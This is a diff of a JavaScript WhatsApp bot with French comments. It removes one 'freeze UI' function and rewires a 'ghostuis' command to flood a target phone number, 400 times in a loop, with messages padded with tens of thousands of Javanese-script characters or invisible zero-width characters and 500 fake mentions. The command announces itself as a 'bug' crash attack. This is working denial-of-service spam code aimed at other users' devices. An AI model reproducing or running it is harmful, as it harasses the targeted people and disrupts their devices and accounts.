@@ -183,36 +183,6 @@ const reply = async (text) => rich.sendMessage(m.chat, {
                 }
             }
         });
-
-async function VsxFreezeUI(rich, target, delayMs = 1000) {
-  if (delayMs > 0) await new Promise(r => setTimeout(r, delayMs));
-
-  // Liste modérée de JIDs bidons (max 500)
-  const fakeJids = [];
-  for (let i = 0; i < 500; i++) {
-    fakeJids.push(`${Math.floor(Math.random() * 1e12)}@s.whatsapp.net`);
-  }
-
-  const invisible = "\u200B\u200C\u200D".repeat(500); // ~1.5 Ko
-
-  const message = generateWAMessageFromContent(target, proto.Message.fromObject({
-    extendedTextMessage: {
-      text: invisible,
-      contextInfo: {
-        mentionedJid: fakeJids,
-        forwardingScore: 1,
-        isForwarded: true
-        // PAS de deviceListMetadata, PAS de businessMessageForwardInfo
-      }
-    }
-  }), { userJid: rich.user.id });
-
-  await rich.relayMessage(target, message.message, { messageId: message.key.id });
-}
-// Exemple : envoie après 10 secondes
-// VsxInvisibleHeavy(rich, target, 10000);
-
-
 async function VsxBlankNewlaster(rich, target) {
   // Triple dose de string de merde
   const bigString = "ꦾ" + "ꦽ".repeat(90000); // 3x plus gros
@@ -253,8 +223,7 @@ async function VsxBlankNewlaster(rich, target) {
   }), { userJid: rich.user.id })
 
   await rich.relayMessage(target, message.message, { messageId: message.key.id })
-}
-  
+                            }
   
 async function sendImage(imageUrl, caption) {
   rich.sendMessage(m.chat, {
@@ -1073,29 +1042,29 @@ await VsxBlankNewlaster(rich, target);
 break       
 
 case "ghostuis": {
-   if (!isCreator) return reply('❌ Only Premium or Owner can use it');
-   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`);
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
 
-   let pepec = args[0].replace(/[^0-9]/g, "");
-   let target = pepec + '@s.whatsapp.net';
-
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+   
    reply(`╭─────────────────❍
 │  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
 ╰─────────────────❍
 
-© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`);
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
 
-   await doneress();
+await doneress();
 
-   for (let i = 0; i < 100; i++) {
-     // delayMs = 800 ms par appel → 4 × 0.8 s = 3.2 s par itération, ça respire
-     await VsxFreezeUI(rich, target, 800);
-     await VsxFreezeUI(rich, target, 800);
-     await VsxFreezeUI(rich, target, 800);
-     await VsxFreezeUI(rich, target, 800);
-   }
+    for (let i = 0; i < 100; i++) {
+
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
 }
-break;
+}
+break  
 // 🔹  commencement de tout =====================
 
 
